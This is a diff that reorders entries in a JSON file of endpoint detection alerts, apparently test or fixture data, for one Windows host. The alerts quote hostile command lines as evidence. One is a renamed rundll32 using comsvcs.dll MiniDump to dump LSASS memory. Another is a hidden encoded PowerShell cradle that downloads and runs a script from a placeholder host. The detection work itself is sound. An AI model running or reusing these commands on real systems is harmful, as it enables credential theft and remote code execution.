@@ -207,28 +207,6 @@
    "detections": [
     {
      "created_at": "2026-12-01T14:05:40Z",
-     "description": "The file name does not match the original name stored in the program.",
-     "detection_id": "DET-DEFENSE-003:{DE300000-0000-0000-0000-000000000008}",
-     "event_id": "{DE300000-0000-0000-0000-000000000008}",
-     "event_timestamp": "2026-12-01T14:02:40Z",
-     "evidence": {
-      "command_line": "updater.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Users\\demo\\AppData\\m.dmp full",
-      "original_file_name": "RUNDLL32.EXE",
-      "parent_process": "powershell.exe",
-      "process": "updater.exe"
-     },
-     "host": "PC-01",
-     "mitre_techniques": [
-      "T1036.003"
-     ],
-     "process": "updater.exe",
-     "risk_score": 72,
-     "rule_id": "DET-DEFENSE-003",
-     "severity": "medium",
-     "title": "Windows tool running under another name"
-    },
-    {
-     "created_at": "2026-12-01T14:05:40Z",
      "description": "Rundll32 called the MiniDump function of comsvcs.dll, a common way to copy LSASS memory. Check which process ID was dumped.",
      "detection_id": "DET-CRED-002:{DE300000-0000-0000-0000-000000000008}",
      "event_id": "{DE300000-0000-0000-0000-000000000008}",
@@ -249,6 +227,28 @@
      "rule_id": "DET-CRED-002",
      "severity": "critical",
      "title": "Process memory dump through comsvcs.dll"
+    },
+    {
+     "created_at": "2026-12-01T14:05:40Z",
+     "description": "The file name does not match the original name stored in the program.",
+     "detection_id": "DET-DEFENSE-003:{DE300000-0000-0000-0000-000000000008}",
+     "event_id": "{DE300000-0000-0000-0000-000000000008}",
+     "event_timestamp": "2026-12-01T14:02:40Z",
+     "evidence": {
+      "command_line": "updater.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Users\\demo\\AppData\\m.dmp full",
+      "original_file_name": "RUNDLL32.EXE",
+      "parent_process": "powershell.exe",
+      "process": "updater.exe"
+     },
+     "host": "PC-01",
+     "mitre_techniques": [
+      "T1036.003"
+     ],
+     "process": "updater.exe",
+     "risk_score": 72,
+     "rule_id": "DET-DEFENSE-003",
+     "severity": "medium",
+     "title": "Windows tool running under another name"
     }
    ],
    "event_id": "{DE300000-0000-0000-0000-000000000008}",
@@ -380,6 +380,27 @@
    "detections": [
     {
      "created_at": "2026-12-01T14:05:40Z",
+     "description": "PowerShell was executed with an encoded-command switch. The decoded command is included as evidence.",
+     "detection_id": "DET-PS-001:{DE300000-0000-0000-0000-000000000005}",
+     "event_id": "{DE300000-0000-0000-0000-000000000005}",
+     "event_timestamp": "2026-12-01T14:01:13Z",
+     "evidence": {
+      "command_line": "powershell.exe -noni -w hidden -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AdQBwAGQAYQB0AGUAcwAuAGUAeABhAG0AcABsAGUALgBpAG4AdgBhAGwAaQBkAC8AYQAuAHAAcwAxACcAKQA=",
+      "decoded_command": "IEX (New-Object Net.WebClient).DownloadString('http://updates.example.invalid/a.ps1')",
+      "process": "powershell.exe"
+     },
+     "host": "PC-01",
+     "mitre_techniques": [
+      "T1059.001"
+     ],
+     "process": "powershell.exe",
+     "risk_score": 85,
+     "rule_id": "DET-PS-001",
+     "severity": "high",
+     "title": "Suspicious encoded PowerShell execution"
+    },
+    {
+     "created_at": "2026-12-01T14:05:40Z",
      "description": "PowerShell fetched remote content and passed it to Invoke-Expression. Some installers do this too.",
      "detection_id": "DET-PS-003:{DE300000-0000-0000-0000-000000000005}",
      "event_id": "{DE300000-0000-0000-0000-000000000005}",
@@ -420,27 +441,6 @@
      "rule_id": "DET-PS-002",
      "severity": "medium",
      "title": "PowerShell launched with evasive options"
-    },
-    {
-     "created_at": "2026-12-01T14:05:40Z",
-     "description": "PowerShell was executed with an encoded-command switch. The decoded command is included as evidence.",
-     "detection_id": "DET-PS-001:{DE300000-0000-0000-0000-000000000005}",
-     "event_id": "{DE300000-0000-0000-0000-000000000005}",
-     "event_timestamp": "2026-12-01T14:01:13Z",
-     "evidence": {
-      "command_line": "powershell.exe -noni -w hidden -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AdQBwAGQAYQB0AGUAcwAuAGUAeABhAG0AcABsAGUALgBpAG4AdgBhAGwAaQBkAC8AYQAuAHAAcwAxACcAKQA=",
-      "decoded_command": "IEX (New-Object Net.WebClient).DownloadString('http://updates.example.invalid/a.ps1')",
-      "process": "powershell.exe"
-     },
-     "host": "PC-01",
-     "mitre_techniques": [
-      "T1059.001"
-     ],
-     "process": "powershell.exe",
-     "risk_score": 85,
-     "rule_id": "DET-PS-001",
-     "severity": "high",
-     "title": "Suspicious encoded PowerShell execution"
     }
    ],
    "event_id": "{DE300000-0000-0000-0000-000000000005}",
@@ -934,27 +934,6 @@
      },
      {
       "created_at": "2026-12-01T14:05:40Z",
-      "description": "PowerShell combined multiple options commonly used to reduce visibility or bypass execution policy.",
-      "detection_id": "DET-PS-002:{DE300000-0000-0000-0000-000000000005}",
-      "event_id": "{DE300000-0000-0000-0000-000000000005}",
-      "event_timestamp": "2026-12-01T14:01:13Z",
-      "evidence": {
-       "command_line": "powershell.exe -noni -w hidden -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AdQBwAGQAYQB0AGUAcwAuAGUAeABhAG0AcABsAGUALgBpAG4AdgBhAGwAaQBkAC8AYQAuAHAAcwAxACcAKQA=",
-       "process": "powershell.exe"
-      },
-      "host": "PC-01",
-      "mitre_techniques": [
-       "T1059.001",
-       "T1562.001"
-      ],
-      "process": "powershell.exe",
-      "risk_score": 70,
-      "rule_id": "DET-PS-002",
-      "severity": "medium",
-      "title": "PowerShell launched with evasive options"
-     },
-     {
-      "created_at": "2026-12-01T14:05:40Z",
       "description": "PowerShell fetched remote content and passed it to Invoke-Expression. Some installers do this too.",
       "detection_id": "DET-PS-003:{DE300000-0000-0000-0000-000000000005}",
       "event_id": "{DE300000-0000-0000-0000-000000000005}",
@@ -974,6 +953,27 @@
       "rule_id": "DET-PS-003",
       "severity": "medium",
       "title": "PowerShell downloaded and ran a script"
+     },
+     {
+      "created_at": "2026-12-01T14:05:40Z",
+      "description": "PowerShell combined multiple options commonly used to reduce visibility or bypass execution policy.",
+      "detection_id": "DET-PS-002:{DE300000-0000-0000-0000-000000000005}",
+      "event_id": "{DE300000-0000-0000-0000-000000000005}",
+      "event_timestamp": "2026-12-01T14:01:13Z",
+      "evidence": {
+       "command_line": "powershell.exe -noni -w hidden -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AdQBwAGQAYQB0AGUAcwAuAGUAeABhAG0AcABsAGUALgBpAG4AdgBhAGwAaQBkAC8AYQAuAHAAcwAxACcAKQA=",
+       "process": "powershell.exe"
+      },
+      "host": "PC-01",
+      "mitre_techniques": [
+       "T1059.001",
+       "T1562.001"
+      ],
+      "process": "powershell.exe",
+      "risk_score": 70,
+      "rule_id": "DET-PS-002",
+      "severity": "medium",
+      "title": "PowerShell launched with evasive options"
      },
      {
       "created_at": "2026-12-01T14:05:40Z",
